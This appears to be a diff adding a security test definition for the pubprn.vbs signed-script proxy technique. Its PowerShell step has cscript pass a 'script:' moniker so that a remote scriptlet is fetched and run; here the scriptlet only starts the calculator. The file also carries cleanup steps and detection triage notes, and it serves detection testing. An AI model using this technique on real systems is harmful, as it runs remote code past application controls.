@@ -1,0 +1,73 @@
+attack_technique: T1216.001
+display_name: 'System Script Proxy Execution: PubPrn'
+tactics:
+  - stealth
+description: 'Adversaries use the signed pubprn.vbs printer script to run remote scriptlets through its script:
+  argument.'
+defenses:
+  - Blocking pubprn.vbs with application control where printers are not published this way.
+tests:
+  - id: f548e308-1c83-4891-9aff-871ba82a0f5d
+    name: Remote scriptlet run through the signed pubprn.vbs
+    description: 'Runs Microsoft''s signed pubprn.vbs with a script: moniker pointing at a remote scriptlet; pubprn
+      passes it to GetObject, which runs the scriptlet''s JScript (starting the calculator).'
+    source:
+      type: art
+      art_guid: 9dd29a1f-1e16-4862-be83-913b10a88f6c
+      art_name: PubPrn.vbs Signed Script Bypass
+      changes: 'The scriptlet URL is pinned to ART''s commit (ART uses master); pubprn.vbs''s path is an input, since
+        it sits under a language folder; success checks a calculator started (newer Windows builds refuse the script:
+        moniker, which shows as a failure to record); cleanup stops only calculators the test started.'
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      remote_payload:
+        description: Scriptlet URL.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1216.001/src/T1216.001.sct
+      pubprn_path:
+        description: pubprn.vbs.
+        type: path
+        default: C:\Windows\System32\Printing_Admin_Scripts\en-US\pubprn.vbs
+    dependencies:
+      - check: if (Test-Path "#{pubprn_path}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: pubprn.vbs is present at the given path
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1216.001-calc.txt"
+        cscript.exe /b "#{pubprn_path}" localhost "script:#{remote_payload}"
+        $n = 0
+        for ($i = 0; $i -lt 20; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1216.001-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started (pubprn.vbs may refuse script: monikers on this build)"; exit 1 }
+        Write-Output "pubprn.vbs ran the remote scriptlet"
+        exit 0
+    success_criteria: A calculator starts from the remote scriptlet.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1216.001-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1216.001-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1216.001-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1216.001-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: 'cscript running pubprn.vbs with a script: argument, scrobj.dll loads and network requests for .sct
+        files from cscript.'
+      false_positives: 'Printer administrators use pubprn.vbs with printer paths, never with script: monikers.'
+    references:
+      - https://attack.mitre.org/techniques/T1216/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1216.001/T1216.001.yaml
